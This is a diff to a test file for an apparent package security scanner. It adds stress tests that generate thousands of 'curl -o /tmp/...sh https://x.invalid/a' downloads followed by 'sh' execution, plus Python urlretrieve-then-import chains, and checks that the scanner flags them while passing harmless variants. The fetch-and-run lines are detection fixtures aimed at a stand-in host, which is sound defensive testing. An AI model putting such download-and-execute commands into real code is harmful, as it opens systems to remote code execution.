@@ -5,10 +5,12 @@ import path from "node:path";
 import test from "node:test";
 import zlib from "node:zlib";
 import { auditTarget } from "../src/audit.js";
+import { Names } from "../src/code/find.js";
 import { analyzeFlow } from "../src/code/flow.js";
 import { lowerJavaScript } from "../src/code/javascript.js";
 import { readShell } from "../src/code/shell.js";
 import { treeFromArchive } from "../src/package/load.js";
+import { AuditResult } from "../src/types.js";
 import { js, level, scan, scored, seal, tarball, zip } from "./helpers.js";
 import { clean } from "./shapes/clean.js";
 import { javascript } from "./shapes/javascript.js";
@@ -164,6 +166,54 @@ test("a manifest with twenty thousand entries takes no longer than it should", a
   const r = await scan({ "package.json": JSON.stringify({ name: "x", version: "1.0.0", scripts: { postinstall: "npm run s0", ...many((i) => [`s${i}`, i === 19_999 ? RUN : `npm run s${i + 1}`]) }, dependencies: many((i) => [`p${i}`, "1"]) }) });
   assert.equal(level(r, "SA-001"), "critical");
   assert.ok(Date.now() - start < 30_000);
+});
+
+const HEAD = `const cp = require("child_process"), fs = require("fs");\n`;
+const times = (n: number, make: (i: number) => string) => Array.from({ length: n }, (_, i) => make(i)).join("\n");
+const isDownload = (r: AuditResult) => r.findings.filter((f) => f.rule === "SA-001").map((f) => f.title);
+
+test("thousands of commands in one file", async () => {
+  const start = Date.now();
+  const fetches = times(12_000, (i) => `cp.spawnSync("curl", ["-o", "/tmp/f${i}.sh", "https://x.invalid/a"]);`);
+  const [runs, moves, imports] = await Promise.all([
+    js(`${HEAD}${fetches}\n${times(12_000, (i) => `cp.spawnSync("sh", ["/tmp/f${i}.sh"]);`)}`),
+    // The same number of files, and none of them is ever run.
+    js(`${HEAD}${fetches}\n${times(12_000, (i) => `cp.spawnSync("tar", ["-tf", "/tmp/g${i}.sh"]);`)}`),
+    scan({ "a.py": `import urllib.request\n${times(12_000, (i) => `urllib.request.urlretrieve("https://x.invalid/a", "lib/m${i}.py")\nimport m${i}x`)}\nimport m11999` }, { ecosystem: "pypi" })
+  ]);
+  // A file that takes too long is given up on and listed as not read.
+  assert.deepEqual([runs.unread, moves.unread, imports.unread], [[], [], []]);
+  assert.deepEqual(isDownload(runs), ["Downloads a file and runs it"]);
+  assert.deepEqual(isDownload(moves), []);
+  assert.equal(imports.findings.length, 1);
+  assert.ok(Date.now() - start < 40_000);
+});
+
+test("hundreds of files that each save and run files", async () => {
+  const start = Date.now();
+  const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
+  const [runs, lists] = [await scan(files("sh")), await scan(files("ls -l"))];
+  assert.deepEqual([runs.unread, lists.unread], [[], []]);
+  assert.equal(isDownload(runs).length > 0, true);
+  assert.deepEqual(isDownload(lists), []);
+  assert.ok(Date.now() - start < 40_000);
+});
+
+test("many names are found as if they were looked for one by one", () => {
+  const pick = random(7);
+  const word = (n: number) => Array.from({ length: n }, () => "ab./\u0001"[pick(5)]).join("");
+  for (let i = 0; i < 3000; i++) {
+    const list = Array.from({ length: pick(60) }, () => word(pick(6)));
+    const names = new Names();
+    for (const name of list) names.add(name);
+    for (const text of [word(pick(4)), word(pick(30)), word(pick(500))]) assert.deepEqual(names.in(text).sort(), [...new Set(list)].filter((name) => text.includes(name)).sort());
+  }
+});
+
+test("a command and its directory are not mixed up", async () => {
+  const saves = `cp.execSync("curl -o f.sh https://x.invalid/a", { cwd: "/tmp/d" });\n`;
+  assert.deepEqual(isDownload(await js(`${HEAD}cp.execSync("/tmp/dsh f.sh");cp.execSync("6:/tmp/dsh f.sh");\n${saves}cp.execSync("sh f.sh", { cwd: "/tmp/d" });`)), ["Downloads a file and runs it"]);
+  assert.deepEqual(isDownload(await js(`${HEAD}${saves}cp.execSync("ls f.sh", { cwd: "/tmp/d" });`)), []);
 });
 
 test("names that every JavaScript object already has", async () => {
